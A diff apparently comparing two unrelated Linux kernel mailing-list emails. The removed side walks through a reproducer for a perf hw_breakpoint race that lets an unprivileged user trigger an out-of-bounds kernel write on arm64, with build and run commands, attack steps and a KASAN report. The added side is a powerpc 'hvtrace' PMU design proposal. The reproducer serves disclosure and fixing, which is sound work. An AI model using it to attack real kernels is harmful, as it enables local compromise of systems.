@@ -1,99 +1,92 @@
-Authentication-Results: smtp.subspace.kernel.org; arc=pass header.oldest-pass=0 smtp.remote-ip=209.85.128.181
-ARC-Seal: i=2; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=pass;
-	t=1797356644;
-	b=Q6E0zJuRh56ZS1TsjeDugLTeaqsaapKwkQsQPXWEKEQkWn6v08zAVZzMES4UWyfml3W6
-	 QxwIG4ELX4An1duZ6LlGtWJQX6ASKW7ejCAhlznjQXuDvA7A8K9xF8Blu7bZGWhBY10vz
-	 RX4lsg1fQ0HijhmuudRJG0B1ymBXwXtT3keKycudvKsWft/jO0aZkodeRPhqAsHkvQL1W
-	 gVHaO/9lP3v/6di2dzaOe7l22IPotMjSvpkH/Pii1pZ0YspEtTx+gxdmP8wVhERMdC75U
-	 4STFzQ5PRcl2rgUHlc6TPKgbYLky4dC7Eblzyrqo0+Z0A9nhNH02/4jH3HODWTYYCBg==
-ARC-Message-Signature: i=2; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1797356644;
-	h=DMARC-Filter:Received:DKIM-Signature:X-Google-DKIM-Signature:
-	 X-Gm-Message-State:X-Gm-Gg:X-Received:MIME-Version:References:
-	 In-Reply-To:From:Date:X-Gm-Features:Message-ID:Subject:To:Cc:
-	 Content-Type;
-	bh=CbO5mlLrFlq1eZIWRsfe8rOuZOYcRTcPHHqqI8KK1S0=;
-	b=epEUdTP/Zfb1uLrmeHcZFHQinyH5pPKiwnuxbOuIbuAtE4P8l8TfuXLpwWWPMvAFPdke
-	 f8EzyxY6Iq4oyF5qf/74dFNIBnESFA0yFKaQqdBynrWRbR9pGs6M782U3HSidYmE6rmu1
-	 esaJO2r7MsCmLcoj3kOGJ69LoYxJlveuR2JJ69JvX70Af0XHHVwZA7VgDDknHMNxpsylR
-	 VLnApvwHo5lbvbht9+wrFpTG7a8qjia5O9XkGfOD/fc7vl3UWRNWDAQ1BfayCZxdgsTIy
-	 QL6YAfBH3M7S9qPUpd3x3NbFBzGwusgcSU4OXANy/PzOr7Bz3OnxRi5n/3YUWtClxWg==
-ARC-Authentication-Results: i=2; smtp.subspace.kernel.org; 
-	dmarc=pass header.from=gmail.com;
-	spf=pass smtp.mailfrom=gmail.com;
-	dkim=pass header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=WUg7a3vg;
-	arc=pass header.oldest-pass=0 smtp.remote-ip=209.85.128.181
-Received: from mail-yw1-f181.google.com (mail-yw1-f181.google.com [209.85.128.181])
-	(using TLSv1.3 with cipher TLS_AES_128_GCM_SHA256 (128/128 bits)
+Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=148.163.156.1
+ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
+	t=1797358143;
+	b=JLIdxUgic5bSk4rZpxLX9/iEquMod13yc/6zQVZL+W9juxNyaulRx8pAiaN2hq+xr8BO
+	 KY/yXaKU+AsZxKShsCbaBCyJ8J8FNn9N0OQ8xvuCsb7wFmVkZHLu4SV1VD3tbWjFTFKVb
+	 N6JoFLoL/Frv/H3UWkFx3s1fpnO1KBZ8DZirW4dZ1X9WSsqU+5RO0qh4GbTMEy97QO748
+	 G/i9HxuPJoTurDeHqqV0qWJQnD6si/bkh2Nck59TW4BtoOiP9MIfsvEqUZYzgNvk+JEHA
+	 Z50cBXv9GHvFbldOogrR1H2BDlRULir2KmtEVevZ1rfqcKKJJzLSXW95ExEUPeJ7C+A==
+ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
+	a=rsa-sha256; c=relaxed/relaxed; t=1797358143;
+	h=DMARC-Filter:Received:DKIM-Signature:Received:Received:Received:
+	 Received:Received:Received:Received:From:To:Cc:Subject:Date:
+	 Message-Id:X-Mailer:MIME-Version:Content-Transfer-Encoding:
+	 X-TM-AS-GCONF:X-Proofpoint-Reinject:X-Proofpoint-Spam-Info:
+	 X-Proofpoint-GUID:X-Authority-Analysis:X-Proofpoint-ORIG-GUID:
+	 X-Proofpoint-Spam-Details-Enc:X-Proofpoint-Virus-Version:
+	 X-Proofpoint-Spam-Details;
+	bh=MkiIZ3P6yJ5XxU9D6EDsTnvi1MycFyosArf8jaPgL0A=;
+	b=sMY1pU0BsLQXxJi4Qoz55HK/m8k8E8nvBMOxtgTZYFE2ezACieDD5xB2SWE1F/jPbi3y
+	 YMJUUWum5XaV9glOFFDljumrYvxreKlz8NVdVtJFdKLl8dQMMLaRYwHKNlbnEMEb9iTN1
+	 25OpmEpiLGhnLwKwxBUB8iAb/pHEzRfVd7W9hF1i76pC/Gy1e11out5RuebjsHmQa61qj
+	 kPpEzRrT8wWN2FtToMjdAFVIejhvI4EZPsI15l3kNXeY7gnZgrUxz78tALqpkybW4RECc
+	 v2/Yz3q3+SJACG6kIi7oGSXt3KwPNgZjLYvkwhy+tXXl51sQ74ytfdICUovUme+XGTQ==
+ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
+	dmarc=pass header.from=linux.ibm.com;
+	spf=pass smtp.mailfrom=linux.ibm.com;
+	dkim=pass header.d=ibm.com header.i=@ibm.com header.a=rsa-sha256 header.s=pp1 header.b="pFI/hxkX";
+	arc=none smtp.remote-ip=148.163.156.1
+Received: from mx0a-001b2d01.pphosted.com (mx0a-001b2d01.pphosted.com [148.163.156.1])
+	(using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
 	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 5438F606A33C
-	for <linux-perf-users@vger.kernel.org>; Tue, 15 Dec 2026 17:44:04 +0000 (UTC)
-DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 5438F606A33C
-Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=gmail.com
-Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=gmail.com
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id E6F3A606A31F;
+	Tue, 15 Dec 2026 18:09:02 +0000 (UTC)
+DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org E6F3A606A31F
+Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=linux.ibm.com
+Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=linux.ibm.com
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key) header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=WUg7a3vg
-Received: by mail-yw1-f181.google.com with SMTP id 00721157ae682-8b0ca1ebc8bso11554417b3.2
-        for <linux-perf-users@vger.kernel.org>; Tue, 15 Dec 2026 09:44:04 -0800 (PST)
-ARC-Seal: i=1; a=rsa-sha256; t=1797356643; cv=none;
-        d=google.com; s=arc-20260327;
-        b=MyN50cRoHvbnlyEgpYPuDI0Mtsnqaxp/h1iGG3UXybwPna4q3q/4jWWR4YlRk0RmU9
-         r6tfdbXuOMWdzW9MbDQDxOyg3n+TpLXEYGnsfnwGcoCCz7Me7+DeEBmLsdKSRJAEKgQQ
-         LrobFFo6NsXP8dQiDX7lTK7JlIcS4e89+wseQhP1ukDqO4BNyQ/fhGUYBX2sSWiZe/ab
-         JKMkKeF+Xq51/jnm/zgniEMHPC/06lwwOhBjstnhJMv3CqySkgCEnd0+LJo52WtfL4Na
-         psVYKq31q8SaCqXSZIVp35ZyXKC/Itn7bJQj7YzwA+Y53D8BRFnP7S++Wr9+XYgTuvTY
-         Lljg==
-ARC-Message-Signature: i=1; a=rsa-sha256; c=relaxed/relaxed; d=google.com; s=arc-20260327;
-        h=cc:to:subject:message-id:date:from:in-reply-to:references
-         :mime-version:dkim-signature;
-        bh=CbO5mlLrFlq1eZIWRsfe8rOuZOYcRTcPHHqqI8KK1S0=;
-        fh=KZTRoJ5fEoUgo4JWheIP+b8ZVCwrp7AUPWQbgH7QdVc=;
-        b=FHwtegtE+qpHJT8lxsQxKudqy4TxaLL+badzB379fNfY6A0UArpbxcZJzp/PBIuh4W
-         IUi++H7ms24+wi8zXdxj4HpGq6D+Ira9mjzHUbtF0zHmGzGSc4ENAGYrlVBSlSj0d0wO
-         9jzAsQ0rt+kV38n/9QRQ/z25bc7OZUffxIgmNWBV2tp2m72G7egKXCO+jSie/nzLNdta
-         EA7doZKCBBfR1RHd1Rwf8oIzzvYyI+BnrZ21enD/6nyFjQiGpHCJG6p6tA4vB5QXRraf
-         C/z8pM80TFcCcAQTOjlFTxZLpR4fWc72DWMlS+QXIZjVxHbbUjMru+BgXcKskWIH3Q6r
-         RUVQ==;
-        darn=vger.kernel.org
-ARC-Authentication-Results: i=1; mx.google.com; arc=none
-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=gmail.com; s=20260707; t=1797356643; x=1797961443; darn=vger.kernel.org;
-        h=content-type:cc:to:subject:message-id:date:from:in-reply-to
-         :references:mime-version:from:to:cc:subject:date:message-id:reply-to
-         :content-type;
-        bh=CbO5mlLrFlq1eZIWRsfe8rOuZOYcRTcPHHqqI8KK1S0=;
-        b=WUg7a3vgfdORpsst+/qftWUpFG/RF4VarK+JKUdhnJ5sjZPGW/hrF0n1m3qALt0yN6
-         fDbA6deA8kYYsttW8UvLcZ5a9q9d1Q6jijIXctfkl5WMcLXoKVnvJ1bvVmP6quGDd/OD
-         9V4jK7q2mMbVDFy/HoBqW8a04h6p5pT0svseE4EgfNxZlZgq3BiSPTwFphaZiZyNQMFo
-         ZMj6TLXTyjri+aI7RZh2DbF1FyCIdrucuKsYngbCESZ9aeXNEsTFLl5+8wD65aPQpkbL
-         uFTGzIA5P908QLSWRux9WikuhkK4EHE5exyIiADg98Jem2sUGeNVsVItCjwmF1llCIJk
-         iYjA==
-X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=1e100.net; s=20260707; t=1797356643; x=1797961443;
-        h=content-type:cc:to:subject:message-id:date:from:in-reply-to
-         :references:mime-version:x-gm-gg:x-gm-message-state:from:to:cc
-         :subject:date:message-id:reply-to:content-type;
-        bh=CbO5mlLrFlq1eZIWRsfe8rOuZOYcRTcPHHqqI8KK1S0=;
-        b=VwmQHQ7U9Hyu7d75G72MX2/zfp4aJ2uhFZhSPmkh4DDxDPDgADew2g4Ilo2Zml5L/G
-         JS+NPkJ0Xf/fMuZ/ko8d6YkLwpb17mfvv6+08uLCoR7vbx9IyBNTdQ5yMNJRTqldtDwt
-         G0dVUH4nFOpWwA65OSHrzoMF/gF8kKJTXYMIwNzsr0bghP+bUuM1VFX67nFekzF5gFRi
-         qnYsgAtkTxUT+C4gaRqDJW0KcT+/pXsv5UEIL/LaZ7A5HeCZ7PREqnulz9MXs8ax0vus
-         t/slWvEtC1UZ4RXZCI4cVn43d/FSkjtdvuMYvsvOKNEhyfyKeNe+pKhKyxBqUogF+L5t
-         Mk3w==
-X-Gm-Message-State: AB4q+uGDeyI3nBd+Xe+zezuuz7SpDT9QBx60qx8VXXv5wb/+PQgnllEn
-	vcy9FRnu0i3M6O3goUEKv1LPLhpMMJURdfAPUwLKraUQuBpG+BEPYF/+xF0Os+JM5RXbJNIYOwP
-	KjbpBUJ5d7G+oN+1Y0cVkcN3Zq/tj6Ms=
-X-Gm-Gg: AZFdTZeu7FDUfZum/z9ftM/3YPevPhLRsrInIMbf5bOSBm8rs5GRG0OaX1cFoCjIlW/
-	2LCWH51gcKmMvEWCawRqKeqcShfhhL9Jg6Y+c4pNCZBUD8p+k1ixaF43y13Dokw7s/A3rycB7Ix
-	ddGXXEbYp6QlnueooNaubmb54+P9RCBMu0mnT9sxTPi3uelSNjnkxdsudXQvqatYTadUcsIi1iM
-	7+6UMwIWK2GOCiODCbndFN9wnsss+Zio+wOgPjVpqsla7w0ltPJJdTYhv97Kj4sfE+x0L3Z8Fir
-	wJSg6ih5DFk6nnSPyV+MpglhZVbIMrjrv2H3inRUjpBL2StD3NWS8j8AzqheL5IGf+4KgzYMg90
-	iV0EQ3i90UlMlwhzxbveFGsyV4J5/CZxCBKAmyCnzbFWGARszxCSLSNO5Uj+8VxXY9RGgu+iE5o
-	J1p3K8SoOVb5ErGtk=
-X-Received: by 2002:a05:690c:e295:20b0:8b5:6584:ae8e with SMTP id
- 00721157ae682-8b7a534b810mr10065957b3.6.1797356643130; Tue, 15 Dec 2026
- 09:44:03 -0800 (PST)
+	dkim=pass (2048-bit key) header.d=ibm.com header.i=@ibm.com header.a=rsa-sha256 header.s=pp1 header.b=pFI/hxkX
+Received: from pps.filterd (m0353729.ppops.net [127.0.0.1])
+	by mx0a-001b2d01.pphosted.com (8.18.1.11/8.18.1.11) with ESMTP id 6BFH0TKn3677581;
+	Tue, 15 Dec 2026 18:08:40 GMT
+DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed; d=ibm.com; h=cc
+	:content-transfer-encoding:date:from:message-id:mime-version
+	:subject:to; s=pp1; bh=MkiIZ3P6yJ5XxU9D6EDsTnvi1MycFyosArf8jaPgL
+	0A=; b=pFI/hxkXcYLsfbzk8Z7mf0RDs9XDSUrSWpva4cNq4VI44rp1KcCZ/P1HK
+	Fb78RiyivLPpewDRdkErWZ0HHcbsS8QJV65OpyTIpW4kWvbcO76wXWR1f3TRJ2EZ
+	g0DourLe2kVqsZIP2yaHCRnTpv2rneFmBUOQKANO/Ju0UBCFTJ6cA5ruVk0RJ0sq
+	czO1AmSETGU7KSUaa5em5t9wZ/MEs/4xpeu4egB21NfV3w9220giyX3F7EwB1waV
+	GHJpN4dXXhDcNW3Si/gm4DMIjl27T/PGyAEzvpS5CfWiBRrs4HyLeh3hlEjkaCVL
+	0h8FMhHrmwxMhiPi7sGbBZNcdJ9TQ==
+Received: from ppma23.wdc07v.mail.ibm.com (5d.69.3da9.ip4.static.sl-reverse.com [169.61.105.93])
+	by mx0a-001b2d01.pphosted.com (PPS) with ESMTPS id 4jgyemh7q5-1
+	(version=TLSv1.3 cipher=TLS_AES_256_GCM_SHA384 bits=256 verify=NOT);
+	Tue, 15 Dec 2026 18:08:39 +0000 (GMT)
+Received: from pps.filterd (ppma23.wdc07v.mail.ibm.com [127.0.0.1])
+	by ppma23.wdc07v.mail.ibm.com (8.18.1.11/8.18.1.11) with ESMTP id 6BFH4eCI3889765;
+	Tue, 15 Dec 2026 18:08:38 GMT
+Received: from smtprelay04.wdc07v.mail.ibm.com ([172.16.1.71])
+	by ppma23.wdc07v.mail.ibm.com (PPS) with ESMTPS id 4jhj3h2qgf-1
+	(version=TLSv1.2 cipher=ECDHE-RSA-AES256-GCM-SHA384 bits=256 verify=NOT);
+	Tue, 15 Dec 2026 18:08:38 +0000 (GMT)
+Received: from smtpav03.wdc07v.mail.ibm.com (smtpav03.wdc07v.mail.ibm.com [10.39.53.230])
+	by smtprelay04.wdc07v.mail.ibm.com (8.14.9/8.14.9/NCO v10.0) with ESMTP id 6BFI8bXW41746924
+	(version=TLSv1/SSLv3 cipher=DHE-RSA-AES256-GCM-SHA384 bits=256 verify=OK);
+	Tue, 15 Dec 2026 18:08:37 GMT
+Received: from smtpav03.wdc07v.mail.ibm.com (unknown [127.0.0.1])
+	by IMSVA (Postfix) with ESMTP id 7372F5805F;
+	Tue, 15 Dec 2026 18:08:37 +0000 (GMT)
+Received: from smtpav03.wdc07v.mail.ibm.com (unknown [127.0.0.1])
+	by IMSVA (Postfix) with ESMTP id 6226B5805C;
+	Tue, 15 Dec 2026 18:08:28 +0000 (GMT)
+Received: from localhost.localdomain (unknown [9.124.220.75])
+	by smtpav03.wdc07v.mail.ibm.com (Postfix) with ESMTP;
+	Tue, 15 Dec 2026 18:08:28 +0000 (GMT)
+From: Athira Rajeev <atrajeev@linux.ibm.com>
+To: peterz@infradead.org, mingo@redhat.com, acme@kernel.org, jolsa@kernel.org,
+        adrian.hunter@intel.com, james.clark@linaro.org, tmricht@linux.ibm.com,
+        maddy@linux.ibm.com, irogers@google.com, namhyung@kernel.org,
+        leo.yan@arm.com, kan.liang@linux.intel.com, ravi.bangoria@amd.com,
+        mark.rutland@arm.com
+Cc: linux-kernel@vger.kernel.org, linux-perf-users@vger.kernel.org,
+        linuxppc-dev@lists.ozlabs.org, atrajeev@linux.ibm.com,
+        hbathini@linux.vnet.ibm.com, tejas05@linux.ibm.com,
+        tshah@linux.ibm.com
+Subject: [RFD] powerpc/perf: saving the PowerVM hypervisor hardware trace into perf.data with an AUX area PMU ("hvtrace")
+Date: Tue, 15 Dec 2026 23:36:30 +0530
+Message-Id: <20261215180630.85159-1-atrajeev@linux.ibm.com>
+X-Mailer: git-send-email 2.39.5 (Apple Git-154)
 X-Mailing-List: linux-perf-users@vger.kernel.org
 List-Id: <linux-perf-users.vger.kernel.org>
 List-Post: <mailto:linux-perf-users@vger.kernel.org>
@@ -103,563 +96,432 @@ List-Unsubscribe: <mailto:linux-perf-users+unsubscribe@vger.kernel.org>
 List-Owner: <mailto:linux-perf-users+owner@vger.kernel.org>
 Precedence: list
 MIME-Version: 1.0
-References: <20261210123103.1212333-2-bestswngs@gmail.com>
-In-Reply-To: <20261210123103.1212333-2-bestswngs@gmail.com>
-From: Weiming Shi <bestswngs@gmail.com>
-Date: Tue, 15 Dec 2026 09:43:27 -0800
-X-Gm-Features: Aa3M54rr8JhS5DJDOPTr4aDySQLiDrYk8jJwrH5UkqgVEautIeE8wLmWd8sjb1g
-Message-ID: <CANgPUi1p82GheOF0Vc2dFFfFGdyndy=zsPW260LyryQeNEdu_Q@mail.gmail.com>
-Subject: Re: [PATCH] perf/hw_breakpoint: Publish attr.bp_type under bp_constraints_lock()
-To: Peter Zijlstra <peterz@infradead.org>, Ingo Molnar <mingo@redhat.com>, 
-	Arnaldo Carvalho de Melo <acme@kernel.org>, Namhyung Kim <namhyung@kernel.org>, 
-	Mark Rutland <mark.rutland@arm.com>, 
-	Alexander Shishkin <alexander.shishkin@linux.intel.com>, Jiri Olsa <jolsa@kernel.org>, 
-	Ian Rogers <irogers@google.com>, Adrian Hunter <adrian.hunter@intel.com>, 
-	James Clark <james.clark@linaro.org>
-Cc: linux-perf-users@vger.kernel.org, linux-kernel@vger.kernel.org, 
-	Frederic Weisbecker <frederic@kernel.org>, co+ee82944c9f40b611@bugs.sh, 
-	Xiang Mei <xmei5@asu.edu>, stable@vger.kernel.org
-Content-Type: text/plain; charset="UTF-8"
+Content-Transfer-Encoding: 8bit
+X-TM-AS-GCONF: 00
+X-Proofpoint-Reinject: loops=2 maxloops=12
+X-Proofpoint-Spam-Info: AW1haW4tMjYxMjE1MDA3MSBTYWx0ZWRfXxIhlHdLmG1K1
+ dCT0wCPRP6syF8L8zXpu/1ilzvn4mhARtaAgkALcUQxE9tanfWO+f7B+9dcs+Q7RRc8q/3upDAg
+ wHmnpf/RPuW2TOoSDhhXBLwP8bOT1xY=
+X-Proofpoint-GUID: LnJCQ8xtVQdT8J2_eghi-Q0dqIm0fdQo
+X-Authority-Analysis: v=2.4 cv=Z4N5j3RA c=1 sm=1 tr=0 ts=6b218228 cx=c_pps
+ a=3Bg1Hr4SwmMryq2xdFQyZA==:117 a=3Bg1Hr4SwmMryq2xdFQyZA==:17
+ a=pUM-KoujPXoA:10 a=VkNPw1HP01LnGYTKEx00:22 a=RnoormkPH1_aCDwRdu11:22
+ a=uAbxVGIbfxUO_5tXvNgY:22 a=VwQbUJbxAAAA:8 a=VnNF1IyMAAAA:8 a=NEAV23lmAAAA:8
+ a=pVIXnU3BdFjo8-3jfroA:9
+X-Proofpoint-ORIG-GUID: AGHI5M7gv9phqlgYSIeW3PkcRiwU1f2y
+X-Proofpoint-Spam-Details-Enc: AW1haW4tMjYxMjE1MDA3MSBTYWx0ZWRfXxufN+QQ+KBvn
+ wyQBZHOwI8JhkrDd7sgoPwhYNZvYKKq+T+85BPVwp5g5IUGDS8LnyeHA8/21aTeQ7H10TS047mG
+ anchHSmzFBZQUtaB99BT9RjellFDugoWDu7Yp4SkDY7CIxha9mYV7biBc29QG9RjFsEWVA6HOPl
+ GeWf10/iT3NGDyZlcgyahMfK2x2r4QitAhnULS3upzIAtSyubVH10FvBCjjlcmXtaXmfvvBgt6P
+ r679J6dgAYEtxhFwgtNnMXh/M8AMYTMfz0MO2CNSvTNlt7NWAP6tX+FyEgleZqWZNF1nI87i8sM
+ 6psfUpuphO//LFfnfoMB1dgnoJYCFl1lJpBk1Qqc3+k12AozA9w+5z0Q7oSt2ZFIv79cE47Ukt4
+ KDGNlJec6s1/KuMTQKSRKba0E407DllLkYVqOY2wMknajpp9yRJXADavlZuoR8cvkHKiyh6A21z
+ AIb5Li2aCZG2pTaLGdw==
+X-Proofpoint-Virus-Version: vendor=baseguard
+ engine=ICAP:2.0.293,Aquarius:18.0.1176,Hydra:6.1.138,FMLib:17.12.100.49
+ definitions=2026-12-15_03,2026-12-14_01,2025-10-01_01
+X-Proofpoint-Spam-Details: rule=outbound_notspam policy=outbound score=0
+ lowpriorityscore=0 clxscore=1011 malwarescore=0 phishscore=0 adultscore=0
+ suspectscore=0 impostorscore=0 priorityscore=1501 spamscore=0 bulkscore=0
+ classifier=typeunknown authscore=0 authtc= authcc= route=outbound adjust=0
+ reason=mlx scancount=1 engine=8.22.0-2612040000 definitions=main-2612150071
 
-Hi,
+RFD: saving the PowerVM hypervisor hardware trace into perf.data
+     with an AUX area PMU ("hvtrace")
+================================================================
 
-Here is a  reproducer for the breakpoint slot-accounting type
-publication race described in the commit message.
+Date:  2026-12-15
+State: discussion
 
-The tested kernel was commit fe6ff8d5d675c01793b9f051d16055dd4aa75244
-(v7.4-rc5, ARCH=arm64) with:
+Sorry for the long mail. I had already posted this work as a series that
+went up to V5, and the review of V5 raised valid design concerns
+(section 3). I followed up on those points in the V5 thread, but the
+discussion did not move forward from there. Looking at it again, I felt
+that the context is hard to follow from the V5 thread alone, and that a
+V6 on top of it would not make that easier. So instead of posting a V6,
+I thought it would be better to summarise the design with an RFD, and to
+explain the details in one place: the problem, what review said, the
+proposed design, and the feedback I am requesting.
 
-```
-CONFIG_SMP=y
-CONFIG_PREEMPT=y
-CONFIG_PERF_EVENTS=y
-CONFIG_HW_PERF_EVENTS=y
-CONFIG_HAVE_HW_BREAKPOINT=y
-# CONFIG_HAVE_MIXED_BREAKPOINTS_REGS is not set
-CONFIG_KASAN=y
-CONFIG_KASAN_GENERIC=y
-CONFIG_KASAN_INLINE=y
-CONFIG_DEBUG_INFO=y
-```
+1. Summary
+==========
 
-KASAN and DEBUG_INFO produce and decode the report. The vulnerable path
-requires an architecture without CONFIG_HAVE_MIXED_BREAKPOINTS_REGS
-(such as arm64, where instruction and data breakpoints map to distinct
-TYPE_INST and TYPE_DATA slot classes); on x86,
-CONFIG_HAVE_MIXED_BREAKPOINTS_REGS=y collapses both classes into index 0
-so find_slot_idx() cannot misclassify a stale attr.bp_type. No kernel
-source modification or panic_on_warn setting is required.
+On powerpc, the hypervisor keeps a hardware trace (HTM) per nest target
+(node, chip) and per core target (node, chip, core). The only way to read
+it is the H_HTM hcall, and only after the trace has been stopped. Today a
+user does this by hand through the htmdump debugfs files, one target at a
+time, and gets one raw file per target.
 
-Dependencies and scheduling setup:
+This RFD asks whether the following design is acceptable, and for
+agreement on its user-visible interface, before the ABI is submitted: a
+perf PMU, "hvtrace", that runs the whole sequence (configure, start,
+stop, dump, deconfigure) for several targets from one "perf record"
+session, and writes the dumped data into the AUX area, so that it ends
+up in perf.data.
 
-- arm64 Linux guest with at least four online CPUs and architectural
-  hardware breakpoints/watchpoints exposed (QEMU -machine virt -cpu max
-  exposes 6 BRPs and 4 WRPs);
-- gcc (or aarch64-linux-gnu-gcc) and glibc/pthread to build the PoC;
-- unprivileged UID/GID 1000 with no capabilities and default
-  kernel.perf_event_paranoid = 2 (user-space breakpoints with
-  exclude_kernel = 1 require no privileges).
+A session is one event group. perf adds a "session event" as the group
+leader; it owns the AUX area. Every other member names one target.
 
-Host command:
+Example usage would be:
 
-```
-qemu-system-aarch64 \
-    -machine virt -cpu max -smp 4 -m 2G \
-    -kernel arch/arm64/boot/Image \
-    -initrd initramfs.cpio \
-    -append "console=ttyAMA0 earlycon panic_on_warn=0 kasan_multi_shot
-rdinit=/init" \
-    -nographic -no-reboot -monitor none
-```
+  perf record -a \
+     -e hvtrace/htm_type=1,nodeindex=0,nodalchipindex=0/ \
+     -e hvtrace/htm_type=2,nodeindex=0,nodalchipindex=0,coreindexonchip=3/ \
+     -- ./workload
+  [ hvtrace: trace stopped, saving it ]
+  [ hvtrace: 2 of 2 targets saved, 536870912 bytes ]
 
-The tested initramfs runs a statically linked binary as `/init`
-(`aarch64-linux-gnu-gcc -O2 -Wall -Wextra -pthread -static -o init poc.c`).
-To build and run it inside an existing arm64 guest instead:
+Two series will follow after this discussion: the kernel side
+(arch/powerpc only) and the perf tools side. The tools series changes
+generic perf record code, so that part needs review from the perf
+maintainers.
 
-```
-gcc -O2 -Wall -Wextra -pthread -o poc poc.c
-./poc 1000 0 4
-```
+2. Background and the problem
+=============================
 
-The reproducer works as follows:
+H_HTM has five operations, used in this order for each target:
 
-1. When started as PID 1 (or root), it forks a child that drops
-   supplementary groups and switches to UID/GID 1000.
-2. The target thread records its own TID and opens 3 HW_BREAKPOINT_W
-   (TYPE_DATA) watchpoints plus 1 modifiable HW_BREAKPOINT_X (TYPE_INST)
-   breakpoint (and 2 extra HW_BREAKPOINT_X breakpoints on the same
-   task), leaving 1 free TYPE_DATA slot out of 4.
-3. On each attempt, 1 modifier thread pinned to CPU 0 and 4 opener
-   threads pinned across CPUs 1..3 synchronize in userspace using atomic
-   flags without timed sleeps.
-4. The modifier thread calls ioctl(xfd, PERF_EVENT_IOC_MODIFY_ATTRIBUTES)
-   to retype xfd from HW_BREAKPOINT_X to HW_BREAKPOINT_W while the
-   opener threads call perf_event_open(HW_BREAKPOINT_W, target_tid, -1,
-   -1, 0). If an opener enters reserve_bp_slot() after modify_bp_slot()
-   commits the TYPE_DATA histogram accounting and drops
-   bp_constraints_lock(), but before hw_breakpoint_copy_attr() publishes
-   bp->attr.bp_type, task_bp_pinned() skips xfd under its stale
-   HW_BREAKPOINT_X type and admits a 5th TYPE_DATA breakpoint for the
-   task.
-5. A hit is counted only when both an extra HW_BREAKPOINT_W open and the
-   X -> W MODIFY_ATTRIBUTES ioctl succeed in the same attempt. Closing
-   the extra watchpoint fd then calls bp_slots_histogram_add() with
-   old == 5, indexing hist->count[4] one element past the 4-entry
-   (kmalloc-16) histogram array.
+  1. CONFIGURE the target.
+  2. START tracing.
+  3. STOP tracing (after the workload of interest).
+  4. DUMP_DATA, repeatedly: each call copies one chunk (offset, physical
+     address, size) and returns H_PARTIAL while more remains, H_SUCCESS
+     for the last chunk. The hcall does not say how much of the last chunk
+     is valid.
+  5. DECONFIGURE.
 
-This is a stochastic race. Across 5 consecutive boots (`./poc 1000 0 4`),
-all 5/5 runs hit on attempt 1 or 2 (< 1 second of user test runtime):
+The hypervisor keeps the hardware trace in a private region of 32 MB to
+8 GB per target, and the only way to read it is the hcall. The partition
+cannot map the trace region, so the data has to be copied out and stored.
+The targets are hardware units, not CPUs. The aim is the normal perf
+workflow: one "perf record" starts the trace, waits for a workload, stops
+the trace and saves every target's data in one perf.data.
 
-```
-[*] uid=1000 gid=1000
-[*] target tid=72, base=3W+1X, extra_x=2, attempts=1000, openers=4, load=0
-[+] HIT attempt=1: 1 extra W event(s), X->W modify succeeded
-[+] closing an extra W; vulnerable kernels should report count[4] OOB
+What needs to be handled via perf:
 
-BUG: KASAN: slab-out-of-bounds in bp_slots_histogram_add
-(include/linux/instrumented.h:112
-include/linux/atomic/atomic-instrumented.h:662
-kernel/events/hw_breakpoint.c:244)
-Write of size 4 at addr fff000000703d410 by task init/72
+  - perf events are scheduled per CPU; the traced units are not CPUs.
+  - The data only exists after the trace has stopped, but "perf record"
+    ends by disabling its events, and a PMU can write AUX data only while
+    its event is enabled. So the data has to be written after the trace
+    window is over and while an AUX event is still enabled.
+  - Each target has its own hardware buffer; a reader must tell them
+    apart in one stream.
+  - The hcalls sleep and may be busy for a period of time, and PMU
+    callbacks run with interrupts off.
 
-CPU: 1 UID: 1000 PID: 72 Comm: init Tainted: G        W
-7.4.0-rc5-gfe6ff8d5d675 #1 PREEMPT(full)
-Call trace:
- show_stack (arch/arm64/kernel/stacktrace.c:503)
- dump_stack_lvl (lib/dump_stack.c:122)
- print_report (mm/kasan/report.c:544)
- kasan_report (mm/kasan/report.c:658)
- kasan_check_range (mm/kasan/generic.c:190 mm/kasan/generic.c:200)
- __kasan_check_write (mm/kasan/shadow.c:38)
- bp_slots_histogram_add (include/linux/instrumented.h:112
-include/linux/atomic/atomic-instrumented.h:662
-kernel/events/hw_breakpoint.c:244)
- toggle_bp_slot.constprop.0 (kernel/events/hw_breakpoint.c:479)
- __release_bp_slot (kernel/events/hw_breakpoint.c:615)
- bp_perf_event_destroy (kernel/events/hw_breakpoint.c:622
-kernel/events/hw_breakpoint.c:943)
- __free_event (kernel/events/core.c:5808)
- _free_event (kernel/events/core.c:5874)
- put_event (kernel/events/core.c:5952)
- perf_event_release_kernel (kernel/events/core.c:6062)
- perf_release (kernel/events/core.c:6072)
- __fput (fs/file_table.c:512)
- fput_close_sync (fs/file_table.c:618)
- __arm64_sys_close (fs/open.c:1574 fs/open.c:1597 fs/open.c:1584 fs/open.c:1584)
- invoke_syscall.constprop.0 (arch/arm64/kernel/syscall.c:35
-arch/arm64/kernel/syscall.c:49)
- el0_svc_common.constprop.0 (arch/arm64/kernel/syscall.c:121)
